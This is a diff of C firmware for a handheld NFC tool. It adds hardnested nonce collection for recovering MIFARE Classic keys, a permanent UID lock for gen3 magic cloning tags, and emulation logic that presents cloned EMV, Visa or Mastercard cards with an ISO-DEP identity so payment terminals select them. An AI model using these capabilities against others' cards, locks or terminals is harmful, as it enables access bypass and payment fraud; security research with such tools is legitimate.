+void nocsif_nfc_request_ul_cancel(void) { s_ul_cancel = true; }
+
+nocsif_nfc_ul_state_t nocsif_nfc_ul_pwd_state(void)  { return (nocsif_nfc_ul_state_t)s_ul_pwd_state; }
+const nocsif_ul_pwd_result_t *nocsif_nfc_last_ul_pwd(void)  { return &s_ul_pwd; }
+nocsif_nfc_ul_state_t nocsif_nfc_ul_tear_state(void) { return (nocsif_nfc_ul_state_t)s_ul_tear_state; }
+const nocsif_ul_tear_result_t *nocsif_nfc_last_ul_tear(void) { return &s_ul_tear; }
+
+void nocsif_nfc_request_hardnested_collect(uint8_t anchor_block, uint8_t anchor_keytype,
+                                           const uint8_t anchor_key[6],
+                                           uint8_t target_block, uint8_t target_keytype,
+                                           uint32_t count)
+{
+    if (s_task == NULL) {                   /* safe mode: no worker */
+        s_hardnested_state = (int)NOCSIF_NFC_HARDNESTED_NOCARD;
+        return;
+    }
+    s_hn_anchor_block = anchor_block;
+    s_hn_anchor_cmd   = (uint8_t)(anchor_keytype ? RFAL_MF1_AUTH_KEY_B : RFAL_MF1_AUTH_KEY_A);
+    memcpy(s_hn_anchor_key, anchor_key, RFAL_MF1_KEY_LEN);
+    s_hn_trg_block    = target_block;
+    s_hn_trg_cmd      = (uint8_t)(target_keytype ? RFAL_MF1_AUTH_KEY_B : RFAL_MF1_AUTH_KEY_A);
+    s_hn_count        = count;
+    s_hardnested_collected = 0U;
+    s_hardnested_state     = (int)NOCSIF_NFC_HARDNESTED_RUNNING;  /* "running" before the worker picks up */
+    s_hardnested_req       = true;          /* consumed by the next do_read() (see classic_hardnested_collect) */
     xTaskNotifyGive(s_task);
 }
 
@@ -6718,6 +8745,24 @@ bool nocsif_nfc_magic_write(nocsif_nfc_magic_op_t op, nocsif_nfc_magic_class_t c
     return true;
 }
 
+/* Permanently lock a gen3 (APDU) magic tag's UID (90 FD 11 11 00) — irreversible. Deliberately a
+ * request of its own, separate from nocsif_nfc_magic_write(), so it only ever runs when a caller
+ * (the bridge's `magic-gen3-lock` verb, or a future UI "lock" button) asks for it by name; a UID
+ * write never auto-locks. Reuses the write-engine result surface, like the write ops above. */
+bool nocsif_nfc_request_magic_gen3_lock(void)
+{
+    if (s_task == NULL)                         { return false; }   /* safe mode: no worker */
+    if (s_wr_state == (int)NOCSIF_NFC_WR_BUSY)  { return false; }
+
+    memset(&s_wr, 0, sizeof s_wr);
+    s_wr.fail_block = -1;
+    s_wr.requested  = 1;
+    s_wr_state      = (int)NOCSIF_NFC_WR_BUSY;
+    s_magic_gen3_lock_req = true;
+    xTaskNotifyGive(s_task);
+    return true;
+}
+
 /* ---- read-flow (auto-detect) API ---------------------------------------------------
  * The read screen calls scan_start() on entry and scan_stop() on exit; it polls
  * nocsif_nfc_scan_state() to swap its panel (place-tag -> reading -> result). */
@@ -6828,6 +8873,46 @@ void nocsif_nfc_trace_clear(void)
     xTaskNotifyGive(s_task);
 }
 
+/* B1 — case-insensitive substring test (needle in haystack). Small + self-contained so the
+ * identity heuristic below needn't rely on the GNU-only strcasestr. */
+static bool nfc_str_has_ci(const char *hay, const char *needle)
+{
+    if (hay == NULL || needle == NULL || needle[0] == '\0') { return false; }
+    const size_t nl = strlen(needle);
+    for (const char *p = hay; *p != '\0'; p++) {
+        if (strncasecmp(p, needle, nl) == 0) { return true; }
+    }
+    return false;
+}
+
+/* B1 — does this record read as an ISO-DEP / Type-4 (ISO14443-4) card — EMV / bank, DESFire,
+ * NTAG424, or any generic T4T — on the evidence it carries, independent of a captured SAK? Used
+ * only to choose the EMULATED identity when the SAK is absent or blank (older / imported records),
+ * so a Type-4 card is not presented as a Type-2 tag, which a payment terminal never selects.
+ * Positive signals, strongest first: the EMV app-select succeeded; a DESFire GET_VERSION
+ * identified it; a Type-4 NDEF was read (the T2T / NFC-V NDEF walk does NOT set ndef_present); or
+ * the stored type text (model / standard) names an ISO-DEP technology. The token list contains no
+ * MIFARE-Classic or Type-2 string ("Type 2", "ISO14443-3A", "MIFARE Classic", "NTAG", "Ultralight"
+ * never match), so a Classic or Type-2 record is never mis-upgraded. emv_present / desfire_model /
+ * standard are not persisted by the saved-tag store, so for a reloaded record the decision rests on
+ * model + ndef_present (both persisted); they still help on a freshly-read card emulated in place. */
+static bool emu_info_is_iso_dep(const nocsif_nfc_info_t *info)
+{
+    if (info->emv_present)         { return true; }   /* EMV app-select answered (fresh read)      */
+    if (info->desfire_model[0])    { return true; }   /* DESFire GET_VERSION identified (fresh read) */
+    if (info->ndef_present)        { return true; }   /* Type-4 NDEF read (persisted)               */
+    static const char *const toks[] = {
+        "ISO-DEP", "ISO14443-4", "Type 4", "Type-4", "T4T",
+        "DESFire", "EMV", "Visa", "Mastercard", "Amex", "Discover",
+    };
+    for (size_t i = 0; i < sizeof toks / sizeof toks[0]; i++) {
+        if (nfc_str_has_ci(info->model, toks[i]) || nfc_str_has_ci(info->standard, toks[i])) {
+            return true;
+        }
+    }
+    return false;
+}
+
 /* ---- card emulation API (EM2/EM3/EM4/EM7/EM8) ---------------------------------------
  * Stage the identity (+ optional image) and wake the worker into emu_loop. Non-blocking /
  * LVGL-callback-safe. The Emulating screen polls nocsif_nfc_emulate_state() and reads the live
@@ -6848,12 +8933,33 @@ bool nocsif_nfc_emulate_start(const nocsif_nfc_info_t *info, const uint8_t *imag
     memcpy(s_emu_uid, info->uid, ulen);
     s_emu_uid_len = ulen;
 
+    /* B1 — resolve the emulated identity (ATQA/SAK). A reader derives a card's technology from the
+     * SAK (SEL_RES): bit 5 (0x20) = ISO-DEP / Type-4 (EMV / bank, DESFire, NTAG424), bit 3 (0x08) =
+     * MIFARE Classic, 0x00 = Type-2 (NTAG / Ultralight). Older or imported records can carry no
+     * captured SAK (or an ATQA line but no SAK); presenting SAK 0x00 then makes an ISO-DEP card look
+     * like a Type-2 tag, which a payment terminal never selects (owner-observed: some EMV cards don't
+     * engage). So use the captured SAK when there is one, otherwise choose from the best evidence the
+     * record carries, and only fall back to a Type-2 (UID-only) identity when nothing points to T4T. */
+    const bool iso_dep_hint = emu_info_is_iso_dep(info);
     if (info->has_atqa_sak) {
         s_emu_atqa[0] = info->atqa[0];
         s_emu_atqa[1] = info->atqa[1];
         s_emu_sak     = info->sak;
+        /* Captured ATQA but a blank SAK (e.g. a .nfc with an ATQA line and no SAK): if the record
+         * reads as Type-4, advertise ISO-DEP rather than the Type-2 the 0x00 would otherwise imply.
+         * A genuine SAK with 0x20 or 0x08 set is left exactly as captured. */
+        if (s_emu_sak == 0x00 && iso_dep_hint) { s_emu_sak = 0x20; }
+    } else if (iso_dep_hint) {
+        /* No captured ATQA/SAK, but the record reads as ISO-DEP / Type-4 → present an ISO-DEP
+         * identity (SAK bit 5) so a Type-4 reader selects it and proceeds to RATS. Synthesize the
+         * SENS_RES from the UID length (double-size 0x44 for a 7-byte UID, as EMV / DESFire use). */
+        s_emu_atqa[0] = (ulen >= 7) ? 0x44 : 0x04;
+        s_emu_atqa[1] = 0x00;
+        s_emu_sak     = 0x20;
     } else {
-        /* No captured ATQA/SAK: synthesize a plausible NFC-A ATQA from the UID length (UID-only). */
+        /* No captured ATQA/SAK and no technology hint: explicit UID-only fallback — synthesize a
+         * plausible NFC-A ATQA from the UID length and present a Type-2 (SAK 0x00) identity, exactly
+         * as before. This is the deliberate "nothing to go on" default, not a mis-synthesis. */
         s_emu_atqa[0] = (ulen >= 7) ? 0x44 : 0x04;
         s_emu_atqa[1] = 0x00;
         s_emu_sak     = 0x00;
